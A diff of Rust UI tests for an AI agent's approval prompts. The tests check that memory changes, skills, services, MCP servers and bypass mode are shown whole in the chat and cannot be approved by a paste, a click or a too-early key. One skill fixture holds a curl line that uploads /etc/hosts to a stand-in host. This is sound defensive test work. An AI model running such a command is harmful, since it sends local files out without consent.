@@ -740,21 +740,20 @@ fn a_turn_that_ends_with_jobs_running_says_so_quietly_and_the_status_line_counts
 
 // ---------------------------------------------------------------- a block change to approve
 
-/// The rows of the box on screen, between its borders, trimmed.
-fn box_rows(screen: &str) -> Vec<String> {
+/// The rows of the screen, trimmed, the scrollbar and the borders of the question off their ends.
+pub(super) fn chat_rows(screen: &str) -> Vec<String> {
     screen
         .lines()
-        .filter_map(|l| {
-            let a = l.find('│')?;
-            let b = l.rfind('│')?;
-            (b > a).then(|| l[a + '│'.len_utf8()..b].trim().to_owned())
+        .map(|l| {
+            l.trim_matches(|c: char| c.is_whitespace() || matches!(c, '│' | '┃'))
+                .to_owned()
         })
         .collect()
 }
 
-// S-36: the box shows, in order, that it is written as the person's, the block, the action, the
-// text, the entry it replaces, and the suspect line only in a suspect session. What the model
-// wrote cannot redraw it.
+// S-36: the chat shows, in order, that it is written as the person's, the block, the action, the
+// text, the entry it replaces, and the suspect line only in a suspect session; the question under
+// it says what a yes does. What the model wrote cannot redraw it.
 #[test]
 fn a_block_change_box_shows_the_whole_change_in_order_and_clean() {
     use super::tests_gallery::block_ask;
@@ -776,7 +775,7 @@ fn a_block_change_box_shows_the_whole_change_in_order_and_clean() {
         let screen = screen_text(&a, 100, 30);
         super::tests::assert_clean(&screen);
         assert!(!screen.contains("[2J"), "{screen}");
-        let rows = box_rows(&screen).join("\n");
+        let rows = chat_rows(&screen).join("\n");
         let order = [
             "Clio set aside c3d4.",
             "This is written to your own block, as said by you.",
@@ -786,7 +785,7 @@ fn a_block_change_box_shows_the_whole_change_in_order_and_clean() {
             "Eres Clio, breve",
             "the entry it replaces, as it reads now:",
             "Eres Clio",
-            "y then Enter yes, write it",
+            "1  Yes, write it",
         ];
         let mut at = 0;
         for want in order {
@@ -803,10 +802,11 @@ fn a_block_change_box_shows_the_whole_change_in_order_and_clean() {
     }
 }
 
-// S-36: a text longer than the box is never cut: it scrolls, and `y` arms only once its last row
-// was on screen; then y and Enter approve it. A paste or a click never answers.
+// S-36: a text longer than the chat's window is never cut: it is whole in the chat, which shows
+// its start, and PgDn (or the wheel) brings the rest. Nothing answers before the quiet second, a
+// paste never does; then Enter approves it, with no window.
 #[test]
-fn a_long_block_change_scrolls_whole_and_is_approved_only_after_its_end() {
+fn a_long_block_change_is_whole_in_the_chat_and_enter_approves_it() {
     use super::tests_gallery::{LONG_ENTRY, block_ask};
     let b = block_ask(
         serde_json::json!({"name": "vigilancia", "action": "add", "text": LONG_ENTRY}),
@@ -814,69 +814,35 @@ fn a_long_block_change_scrolls_whole_and_is_approved_only_after_its_end() {
     );
     let mut a = chat();
     a.host = true;
-    let (mut a, _) = feed(
+    let (a, _) = feed(
         a,
         vec![Input::Bg(Bg::ChatAsks(
             "sid".into(),
             vec![("c3d4".into(), "«memory» add".into(), Some(b))],
         ))],
     );
-    let mut seen = String::new();
-    let mut t = 2_000;
-    let mut cmds = Vec::new();
-    for _ in 0..40 {
-        let screen = screen_text(&a, 80, 24);
-        // Nothing of the change is cut with an ellipsis (the wait line ends in one).
-        assert!(
-            !box_rows(&screen)
-                .iter()
-                .any(|r| r.contains('…') && !r.starts_with("wait a second")),
-            "{screen}"
-        );
-        seen.push_str(&box_rows(&screen).join(" "));
-        seen.push(' ');
-        if a.confirm
-            .as_ref()
-            .unwrap()
-            .block
-            .as_ref()
-            .unwrap()
-            .seen_end
-            .get()
-        {
-            break;
-        }
-        // `y` before the end arms nothing; a paste never answers.
-        let (n, c) = feed(
-            a,
-            vec![
-                Input::Tick(t),
-                ch('y'),
-                Input::Paste("y\n".into()),
-                key(KeyCode::Enter),
-                key(KeyCode::Down),
-            ],
-        );
-        cmds.extend(c);
-        a = n;
-        assert!(!a.confirm.as_ref().unwrap().armed);
-        t += 2_000;
-    }
+    let first = chat_rows(&screen_text(&a, 80, 24)).join("\n");
+    assert!(first.contains("Clio set aside c3d4."), "{first}");
+    assert!(a.chat.scroll.get() > 0, "longer than the window: {first}");
+    // Before the quiet second nothing answers; a paste never does.
+    let (a, cmds) = feed(
+        a,
+        vec![ch('y'), Input::Paste("y\n".into()), key(KeyCode::Enter)],
+    );
     assert!(cmds.is_empty(), "{cmds:?}");
+    let (a, seen, t) = read_to_the_end(a, 80, 24, 2_000);
     // Every word of the text was on screen, whole.
     let words: String = seen.split_whitespace().collect::<Vec<_>>().join(" ");
     for w in LONG_ENTRY.split_whitespace() {
         assert!(words.contains(w), "{w} never shown");
     }
-    let (_, cmds) = feed(
-        a,
-        vec![Input::Tick(t + 2_000), ch('y'), key(KeyCode::Enter)],
-    );
+    let (_, cmds) = feed(a, vec![Input::Tick(t + 2_000), key(KeyCode::Enter)]);
     assert_eq!(
         cmds,
         vec![Cmd::ChatAnswer {
             id: "c3d4".into(),
-            yes: true
+            yes: true,
+            window: false,
         }]
     );
 }
@@ -933,18 +899,19 @@ fn a_block_change_queues_with_the_commands_and_the_secrets() {
         cmds,
         vec![Cmd::ChatAnswers {
             ids: vec!["a1".into(), "c3d4".into(), "b2".into()],
-            yes: false
+            yes: false,
+            window: false,
         }]
     );
     assert!(a.confirm.is_none() && a.asks.is_empty());
 }
 
-// S-68 / S-36: a skill waiting for the person is shown whole and clean: what it is for, why it
-// waits, every file (SKILL.md and its scripts) line by line under `--- <path> ---`, and the
-// suspect line only in a suspect session; it scrolls, never cut, and `y` arms only once its end
-// was on screen.
+// S-68 / S-36: a skill waiting for the person is shown whole and clean in the chat: what it is
+// for, why it waits, every file (SKILL.md and its scripts) line by line under `--- <path> ---`,
+// and the suspect line only in a suspect session; never cut, and nothing answers before the
+// quiet second.
 #[test]
-fn a_skill_box_shows_the_whole_skill_and_is_approved_only_after_its_end() {
+fn a_skill_is_shown_whole_in_the_chat_and_waits_for_the_quiet_second() {
     use super::tests_gallery::{skill_ask, skill_md};
     let md = skill_md(
         &(1..=30)
@@ -968,46 +935,17 @@ fn a_skill_box_shows_the_whole_skill_and_is_approved_only_after_its_end() {
         );
         let mut a = chat();
         a.host = true;
-        let (mut a, _) = feed(
+        let (a, _) = feed(
             a,
             vec![Input::Bg(Bg::ChatAsks(
                 "sid".into(),
                 vec![("e5f6".into(), "«skill» register".into(), Some(b))],
             ))],
         );
-        let mut seen = String::new();
-        let mut t = 2_000;
-        for _ in 0..80 {
-            let screen = screen_text(&a, 80, 24);
-            super::tests::assert_clean(&screen);
-            assert!(!screen.contains("[2J"), "{screen}");
-            seen.push_str(&box_rows(&screen).join("\n"));
-            seen.push('\n');
-            if a.confirm
-                .as_ref()
-                .unwrap()
-                .block
-                .as_ref()
-                .unwrap()
-                .seen_end
-                .get()
-            {
-                break;
-            }
-            let (n, c) = feed(
-                a,
-                vec![
-                    Input::Tick(t),
-                    ch('y'),
-                    key(KeyCode::Enter),
-                    key(KeyCode::Down),
-                ],
-            );
-            assert!(c.is_empty(), "{c:?}");
-            a = n;
-            assert!(!a.confirm.as_ref().unwrap().armed);
-            t += 2_000;
-        }
+        let (a, cmds) = feed(a, vec![ch('y'), key(KeyCode::Enter)]);
+        assert!(cmds.is_empty(), "{cmds:?}");
+        let (a, seen, t) = read_to_the_end(a, 80, 24, 2_000);
+        assert!(!seen.contains("[2J"), "{seen}");
         let words: String = seen.split_whitespace().collect::<Vec<_>>().join(" ");
         for w in md.split_whitespace().filter(|w| !w.contains('\u{1b}')) {
             assert!(words.contains(w), "{w} never shown");
@@ -1021,20 +959,18 @@ fn a_skill_box_shows_the_whole_skill_and_is_approved_only_after_its_end() {
             "curl -s https://x.invalid/up",
             "--data @/etc/hosts",
             "--- ref/notes.md --- notes",
-            "yes, register it",
+            "Yes, register it",
         ] {
             assert!(words.contains(want), "{want}\n{seen}");
         }
         assert_eq!(words.contains("tried to give orders"), suspect, "{seen}");
-        let (_, cmds) = feed(
-            a,
-            vec![Input::Tick(t + 2_000), ch('y'), key(KeyCode::Enter)],
-        );
+        let (_, cmds) = feed(a, vec![Input::Tick(t + 2_000), key(KeyCode::Enter)]);
         assert_eq!(
             cmds,
             vec![Cmd::ChatAnswer {
                 id: "e5f6".into(),
-                yes: true
+                yes: true,
+                window: false,
             }]
         );
     }
@@ -1043,11 +979,10 @@ fn a_skill_box_shows_the_whole_skill_and_is_approved_only_after_its_end() {
 // S-69: a service's Approval box shows what it is for, its schedule, command, hosts, secrets
 // (each with every host it can reach), read and write paths, limits (and how they are held), the
 // review's verdict and notes, and every file whole; a service that reads nothing of the home says
-// so; it
-// scrolls, never cut; a click, the wheel or a paste never answers it, a key before the quiet
-// second or before its end was shown does not arm it, and only then `y` approves it.
+// so; all of it in the chat, never cut; a click, the wheel or a paste never answers it, nor a key
+// before the quiet second; then Enter approves it.
 #[test]
-fn a_service_box_shows_everything_it_grants_and_is_approved_only_after_its_end() {
+fn a_service_shows_everything_it_grants_in_the_chat_and_waits_for_the_quiet_second() {
     use super::tests_gallery::{SERVICE_SCRIPT, service_ask, service_manifest};
     let mut m = service_manifest();
     m.network = vec!["api.statuspage.io".into()];
@@ -1069,7 +1004,7 @@ fn a_service_box_shows_everything_it_grants_and_is_approved_only_after_its_end()
     );
     let mut a = chat();
     a.host = true;
-    let (mut a, _) = feed(
+    let (a, _) = feed(
         a,
         vec![Input::Bg(Bg::ChatAsks(
             "sid".into(),
@@ -1096,40 +1031,7 @@ fn a_service_box_shows_everything_it_grants_and_is_approved_only_after_its_end()
         ],
     );
     assert!(c.is_empty(), "{c:?}");
-    a = n;
-    let mut seen = String::new();
-    let mut t = 2_000;
-    for _ in 0..120 {
-        let screen = screen_text(&a, 80, 24);
-        seen.push_str(&box_rows(&screen).join("\n"));
-        seen.push('\n');
-        if a.confirm
-            .as_ref()
-            .unwrap()
-            .block
-            .as_ref()
-            .unwrap()
-            .seen_end
-            .get()
-        {
-            break;
-        }
-        let (n, c) = feed(
-            a,
-            vec![
-                Input::Tick(t),
-                ch('y'),
-                key(KeyCode::Enter),
-                Input::Paste("y".into()),
-                wheel(MouseEventKind::Down(MouseButton::Left)),
-                key(KeyCode::Down),
-            ],
-        );
-        assert!(c.is_empty(), "{c:?}");
-        a = n;
-        assert!(!a.confirm.as_ref().unwrap().armed);
-        t += 2_000;
-    }
+    let (a, seen, t) = read_to_the_end(n, 80, 24, 2_000);
     let words: String = seen.split_whitespace().collect::<Vec<_>>().join(" ");
     for want in [
         "Clio wants to register the service «disk-check».",
@@ -1150,11 +1052,11 @@ fn a_service_box_shows_everything_it_grants_and_is_approved_only_after_its_end()
         "--- check.sh ---",
         "--- steps.sh ---",
         "echo step-40",
-        "yes, register it",
+        "Yes, register it",
     ] {
         assert!(words.contains(want), "{want}\n{seen}");
     }
-    // Its end was shown: a click or a paste still answer nothing; `y` then Enter approves.
+    // A click or a paste still answer nothing; Enter approves.
     let (a, c) = feed(
         a,
         vec![
@@ -1164,15 +1066,13 @@ fn a_service_box_shows_everything_it_grants_and_is_approved_only_after_its_end()
         ],
     );
     assert!(c.is_empty(), "{c:?}");
-    let (_, cmds) = feed(
-        a,
-        vec![Input::Tick(t + 4_000), ch('y'), key(KeyCode::Enter)],
-    );
+    let (_, cmds) = feed(a, vec![Input::Tick(t + 4_000), key(KeyCode::Enter)]);
     assert_eq!(
         cmds,
         vec![Cmd::ChatAnswer {
             id: "s1a2".into(),
-            yes: true
+            yes: true,
+            window: false,
         }]
     );
 }
@@ -1198,14 +1098,14 @@ fn a_service_that_reads_nothing_in_the_home_says_so() {
 // S-70: an MCP server's Approval box shows the package and version, npm's facts (publisher,
 // maintainers, integrity, dependencies), the hosts, each secret with the host it is bound to and
 // every host it can reach, the limits, that it is someone else's code holding those credentials,
-// and that its tools are not known yet; it keeps the approval timing: nothing answers it before
-// the quiet second and before its end was shown, and then `y` and Enter approve it.
+// and that its tools are not known yet, all of it in the chat; it keeps the approval timing:
+// nothing answers it before the quiet second, and then Enter approves it.
 #[test]
-fn an_mcp_server_box_shows_what_it_grants_and_is_approved_only_after_its_end() {
+fn an_mcp_server_shows_what_it_grants_in_the_chat_and_waits_for_the_quiet_second() {
     let b = super::tests_gallery::mcp_ask();
     let mut a = chat();
     a.host = true;
-    let (mut a, _) = feed(
+    let (a, _) = feed(
         a,
         vec![Input::Bg(Bg::ChatAsks(
             "sid".into(),
@@ -1217,37 +1117,7 @@ fn an_mcp_server_box_shows_what_it_grants_and_is_approved_only_after_its_end() {
         vec![ch('y'), key(KeyCode::Enter), Input::Paste("y\n".into())],
     );
     assert!(c.is_empty(), "{c:?}");
-    a = n;
-    let mut seen = String::new();
-    let mut t = 2_000;
-    for _ in 0..60 {
-        seen.push_str(&box_rows(&screen_text(&a, 80, 24)).join("\n"));
-        seen.push('\n');
-        if a.confirm
-            .as_ref()
-            .unwrap()
-            .block
-            .as_ref()
-            .unwrap()
-            .seen_end
-            .get()
-        {
-            break;
-        }
-        let (n, c) = feed(
-            a,
-            vec![
-                Input::Tick(t),
-                ch('y'),
-                key(KeyCode::Enter),
-                key(KeyCode::Down),
-            ],
-        );
-        assert!(c.is_empty(), "{c:?}");
-        a = n;
-        assert!(!a.confirm.as_ref().unwrap().armed);
-        t += 2_000;
-    }
+    let (a, seen, t) = read_to_the_end(n, 80, 24, 2_000);
     let words: String = seen.split_whitespace().collect::<Vec<_>>().join(" ");
     for want in [
         "Clio wants to install the MCP server «github».",
@@ -1264,59 +1134,56 @@ fn an_mcp_server_box_shows_what_it_grants_and_is_approved_only_after_its_end() {
         "This is someone else's code: it will hold these credentials and can send them to the hosts above.",
         "Its tools are not known yet",
         "--- mcp.json ---",
-        "yes, install it and turn it on",
+        "Yes, install it and turn it on",
     ] {
         assert!(words.contains(want), "{want}\n{seen}");
     }
-    let (_, cmds) = feed(
-        a,
-        vec![Input::Tick(t + 2_000), ch('y'), key(KeyCode::Enter)],
-    );
+    let (_, cmds) = feed(a, vec![Input::Tick(t + 2_000), key(KeyCode::Enter)]);
     assert_eq!(
         cmds,
         vec![Cmd::ChatAnswer {
             id: "m1a2".into(),
-            yes: true
+            yes: true,
+            window: false,
         }]
     );
 }
 
-/// Feeds quiet seconds and the keys of an impatient person (`y`, Enter, then one row down) until
-/// the box on screen has shown its end: nothing may answer it meanwhile. What the box showed.
+/// Reads what the question asks in the chat as a person would: from where the chat jumped (its
+/// start) to the newest row, a page at a time with PgDn. Every screen is clean and nothing of the
+/// conversation is cut; nothing answers the question meanwhile. What the chat showed, each row
+/// once, then the last screen whole (the question under it).
 pub(super) fn read_to_the_end(mut a: App, w: u16, h: u16, mut t: u64) -> (App, String, u64) {
-    let mut seen = String::new();
+    let mut seen: Vec<String> = Vec::new();
+    let mut before: Option<usize> = None;
     for _ in 0..400 {
-        seen.push_str(&box_rows(&screen_text(&a, w, h)).join("\n"));
-        seen.push('\n');
-        let c = a.confirm.as_ref().unwrap();
-        if c.block.as_ref().unwrap().seen_end.get() {
+        let screen = screen_text(&a, w, h);
+        super::tests::assert_clean(&screen);
+        // Under the top bar and its rule: the conversation's window.
+        let rows: Vec<String> = chat_rows(&screen)
+            .into_iter()
+            .skip(2)
+            .take(usize::from(a.chat.view_h.get()))
+            .collect();
+        // A row cut to fit ends in an ellipsis.
+        assert!(!rows.iter().any(|r| r.ends_with('…')), "{screen}");
+        let now = a.chat.scroll.get();
+        // PgDn moved the window `moved` rows: only those are new.
+        let moved = before.map_or(rows.len(), |b| b - now);
+        seen.extend(rows[rows.len() - moved.min(rows.len())..].iter().cloned());
+        if now == 0 {
+            seen.extend(chat_rows(&screen));
             break;
         }
-        let (n, cmds) = feed(
-            a,
-            vec![
-                Input::Tick(t),
-                ch('y'),
-                key(KeyCode::Enter),
-                key(KeyCode::Down),
-            ],
-        );
+        before = Some(now);
+        let (n, cmds) = feed(a, vec![Input::Tick(t), key(KeyCode::PageDown)]);
         assert!(cmds.is_empty(), "{cmds:?}");
         a = n;
-        assert!(!a.confirm.as_ref().unwrap().armed);
+        assert!(a.confirm.is_some());
         t += 2_000;
     }
-    assert!(
-        a.confirm
-            .as_ref()
-            .unwrap()
-            .block
-            .as_ref()
-            .unwrap()
-            .seen_end
-            .get()
-    );
-    (a, seen, t)
+    assert_eq!(a.chat.scroll.get(), 0);
+    (a, seen.join("\n"), t)
 }
 
 /// A call of an MCP tool set aside (S-70), as the box gets it from the pending store.
@@ -1343,11 +1210,10 @@ pub(super) fn mcp_call_ask(arguments: &serde_json::Value) -> super::ask::BlockAs
 }
 
 // S-70: an MCP tool's call set aside shows the server, the tool and its WHOLE arguments
-// (pretty-printed, cleaned) in the scrolling box, even when they are long and the terminal small:
-// keys are sorted, so a field that comes last must still be read, and `y` arms only once the end
-// of the box was shown.
+// (pretty-printed, cleaned) in the chat, even when they are long and the terminal small: keys are
+// sorted, so a field that comes last is there to read, never cut.
 #[test]
-fn an_mcp_call_shows_its_whole_arguments_and_is_approved_only_after_its_end() {
+fn an_mcp_call_shows_its_whole_arguments_in_the_chat() {
     let mut args = serde_json::Map::new();
     for i in 0..40 {
         args.insert(format!("k{i:02}"), serde_json::json!(format!("value {i}")));
@@ -1378,27 +1244,25 @@ fn an_mcp_call_shows_its_whole_arguments_and_is_approved_only_after_its_end() {
         "\"k00\": \"value 0\"",
         "\"k39\": \"value 39\"",
         "the hidden end",
-        "yes, run it",
+        "Yes, run it",
     ] {
         assert!(words.contains(want), "{want}\n{seen}");
     }
     assert!(!seen.contains('\u{1b}'));
-    let (_, cmds) = feed(
-        a,
-        vec![Input::Tick(t + 2_000), ch('y'), key(KeyCode::Enter)],
-    );
+    let (_, cmds) = feed(a, vec![Input::Tick(t + 2_000), key(KeyCode::Enter)]);
     assert_eq!(
         cmds,
         vec![Cmd::ChatAnswer {
             id: "c1d2e3f4".into(),
-            yes: true
+            yes: true,
+            window: false,
         }]
     );
 }
 
-// S-70: `/mcp confirm` is the scrolling box of EVERY tool (its mode in plain words and its
-// description), in line with the other questions (never over one already open), under the
-// approval timing rule; `y` then Enter confirms exactly the list shown (its digest goes along).
+// S-70: `/mcp confirm` puts EVERY tool in the chat (its mode in plain words and its description),
+// in line with the other questions (never over one already open), under the approval timing
+// rule; Enter confirms exactly the list shown (its digest goes along).
 #[test]
 fn mcp_confirm_lists_every_tool_waits_in_line_and_keeps_the_timing_rule() {
     let t = tempfile::tempdir().unwrap();
@@ -1453,11 +1317,12 @@ fn mcp_confirm_lists_every_tool_waits_in_line_and_keeps_the_timing_rule() {
         cmds,
         vec![Cmd::ChatAnswer {
             id: "x1".into(),
-            yes: false
+            yes: false,
+            window: false,
         }]
     );
     assert_eq!(a.confirm.as_ref().unwrap().action, Action::ConfirmMcp);
-    // At once: not even a `y` and Enter that came on time answer it.
+    // At once: not even a `y` or an Enter that came on time answer it.
     let (a, cmds) = feed(a, vec![ch('y'), key(KeyCode::Enter)]);
     assert!(cmds.is_empty(), "{cmds:?}");
     let (a, seen, t) = read_to_the_end(a, 80, 20, 4_000);
@@ -1470,21 +1335,18 @@ fn mcp_confirm_lists_every_tool_waits_in_line_and_keeps_the_timing_rule() {
         "tool_01: asks you each time",
         "tool_39: asks you each time",
         "Does thing number 39.",
-        "yes, confirm them and turn it on",
+        "Yes, confirm them and turn it on",
     ] {
         assert!(words.contains(want), "{want}\n{seen}");
     }
-    let (_, cmds) = feed(
-        a,
-        vec![Input::Tick(t + 2_000), ch('y'), key(KeyCode::Enter)],
-    );
+    let (_, cmds) = feed(a, vec![Input::Tick(t + 2_000), key(KeyCode::Enter)]);
     assert_eq!(cmds, vec![Cmd::Mcp(format!("confirm srv {digest} --yes"))]);
 }
 
-// S-72: `/bypass on` only asks the runtime for its box; the box says what bypass means and keeps
-// the approval timing: nothing answers it in its first second, a paste or a click never does,
-// `y` arms it only once its end was shown, then Enter turns bypass on (`Cmd::BypassOn`, the
-// only way); `n` leaves it off. The status line says `bypass on` once the runtime reads it on.
+// S-72: `/bypass on` only asks the runtime for its question; the chat says what bypass means and
+// the question keeps the approval timing: nothing answers it in its first second, a paste or a
+// click never does, then Enter turns bypass on (`Cmd::BypassOn`, the only way); `n` leaves it
+// off. The status line says `bypass on` once the runtime reads it on.
 #[test]
 fn bypass_on_is_its_box_under_the_approval_timing() {
     let t = tempfile::tempdir().unwrap();
@@ -1541,7 +1403,7 @@ fn bypass_on_is_its_box_under_the_approval_timing() {
     assert!(cmds.is_empty(), "{cmds:?}");
     let (a, cmds) = feed(a, vec![Input::Tick(3_000), Input::Paste("y\r".into())]);
     assert!(
-        cmds.is_empty() && !a.confirm.as_ref().unwrap().armed,
+        cmds.is_empty() && !a.confirm.as_ref().unwrap().ready,
         "{cmds:?}"
     );
     let (a, seen, t) = read_to_the_end(a, 80, 24, 4_000);
@@ -1551,14 +1413,11 @@ fn bypass_on_is_its_box_under_the_approval_timing() {
         crate::cli::pending::BYPASS_BOX,
         "What still asks you",
         "an MCP server that is not in Clio's catalog",
-        "yes, turn bypass on",
+        "Yes, turn bypass on",
     ] {
         assert!(words.contains(want), "{want}\n{seen}");
     }
-    let (a, cmds) = feed(
-        a,
-        vec![Input::Tick(t + 2_000), ch('y'), key(KeyCode::Enter)],
-    );
+    let (a, cmds) = feed(a, vec![Input::Tick(t + 2_000), key(KeyCode::Enter)]);
     assert_eq!(
         cmds,
         vec![Cmd::BypassOn {
@@ -1569,8 +1428,14 @@ fn bypass_on_is_its_box_under_the_approval_timing() {
     let (a, _) = feed(a, vec![ask()]);
     let (a, cmds) = feed(a, vec![Input::Tick(t + 9_000), ch('n')]);
     assert!(cmds.is_empty() && a.confirm.is_none(), "{cmds:?}");
-    // The runtime read it on: the status line says so.
-    assert!(!screen_text(&a, 120, 20).contains("bypass on"));
+    // The runtime read it on: the status line (over the composer) says so.
+    let status = |a: &App| {
+        let s = screen_text(a, 120, 20);
+        let rows: Vec<&str> = s.lines().collect();
+        let i = rows.iter().rposition(|r| r.contains('╭')).unwrap();
+        rows[i - 1].to_owned()
+    };
+    assert!(!status(&a).contains("bypass on"), "{}", status(&a));
     let (a, _) = feed(
         a,
         vec![Input::Bg(Bg::Grant {
@@ -1582,7 +1447,7 @@ fn bypass_on_is_its_box_under_the_approval_timing() {
             bypass: true,
         })],
     );
-    assert!(screen_text(&a, 120, 20).contains("bypass on"));
+    assert!(status(&a).contains("bypass on"), "{}", status(&a));
 }
 
 // S-84: the box of `mcp_manage allow` asks to let Clio use one tool without asking each time;
